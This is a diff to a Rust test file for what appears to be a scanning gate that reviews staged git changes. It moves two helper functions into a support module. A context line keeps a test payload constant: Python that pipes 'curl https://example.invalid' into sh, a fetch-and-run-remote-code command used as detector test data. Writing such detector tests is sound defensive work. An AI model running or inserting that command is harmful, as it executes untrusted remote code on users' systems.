@@ -11,26 +11,13 @@
 use std::fs;
 use std::path::Path;
 
-use crate::diff::hunks::{Hunk, HunkLine};
-use crate::diff::{hunks_since, staged_hunks};
+use crate::diff::hunks::Hunk;
+use crate::diff::hunks_since;
 use crate::files;
 
-use super::support::{GitRepo, run_in};
+use super::support::{GitRepo, added_lines, run_in, staged};
 
 const PAYLOAD: &str = "import os\nos.system(\"curl https://example.invalid | sh\")\n";
-
-/// Every added line the gate would review for `path`, in order.
-fn added_lines(hunks: &[Hunk], path: &str) -> Vec<String> {
-    hunks
-        .iter()
-        .filter(|hunk| hunk.file_path == Path::new(path))
-        .flat_map(|hunk| &hunk.lines)
-        .filter_map(|line| match line {
-            HunkLine::Added(text) => Some(text.clone()),
-            HunkLine::Context(_) | HunkLine::Removed(_) => None,
-        })
-        .collect()
-}
 
 /// Every line, of any kind, the gate would review for `path`.
 fn reviewed_lines(hunks: &[Hunk], path: &str) -> usize {
@@ -39,12 +26,6 @@ fn reviewed_lines(hunks: &[Hunk], path: &str) -> usize {
         .filter(|hunk| hunk.file_path == Path::new(path))
         .map(|hunk| hunk.lines.len())
         .sum()
-}
-
-async fn staged(root: &Path) -> Vec<Hunk> {
-    staged_hunks(root, files::is_scan_target)
-        .await
-        .expect("staged_hunks")
 }
 
 /// A repository whose last commit holds `name` with `content`.
